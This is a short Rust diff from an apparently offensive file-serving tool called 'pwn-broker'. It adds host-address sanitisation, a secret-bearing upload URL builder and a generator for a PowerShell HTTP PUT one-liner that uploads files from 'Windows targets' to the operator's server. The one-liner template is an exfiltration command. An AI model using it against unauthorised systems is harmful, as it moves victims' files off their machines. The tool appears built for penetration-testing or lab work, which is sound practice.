@@ -7,17 +7,48 @@ use std::path::{Path, PathBuf};
 
 use crate::broker::model::ServedFile;
 
-pub fn base_url(address: &str, port: u16) -> String {
-    let host = if address.contains(':') {
-        format!("[{address}]")
+/// Validate that a `serve` host/IP address contains only safe URL host characters
+/// (never whitespace, quotes, or shell metacharacters).
+pub fn sanitize_serve_address(address: &str) -> String {
+    let trimmed = address.trim().trim_matches(['[', ']']);
+    if !trimmed.is_empty()
+        && trimmed
+            .chars()
+            .all(|c| c.is_ascii_alphanumeric() || matches!(c, '.' | '-' | ':'))
+    {
+        trimmed.to_string()
     } else {
-        address.to_string()
+        "127.0.0.1".to_string()
+    }
+}
+
+pub fn base_url(address: &str, port: u16) -> String {
+    let clean = sanitize_serve_address(address);
+    let host = if clean.contains(':') {
+        format!("[{clean}]")
+    } else {
+        clean
     };
     if port == 80 {
         format!("http://{host}")
     } else {
         format!("http://{host}:{port}")
     }
+}
+
+/// Upload base URL ending in `/` (matching `pwn-broker/serving.py`).
+pub fn upload_base_url(address: &str, port: u16, secret: &str) -> String {
+    let base = base_url(address, port);
+    let encoded_secret = percent_encode_path(secret);
+    format!("{base}/{encoded_secret}/")
+}
+
+/// PowerShell HTTP PUT upload one-liner for Windows targets.
+pub fn windows_upload_line(upload_url_template: &str) -> String {
+    format!(
+        "irm -Method Put -InFile <file> {}",
+        powershell_quoted(upload_url_template)
+    )
 }
 
 /// Enumerate every file served by `pwn-broker serve`:
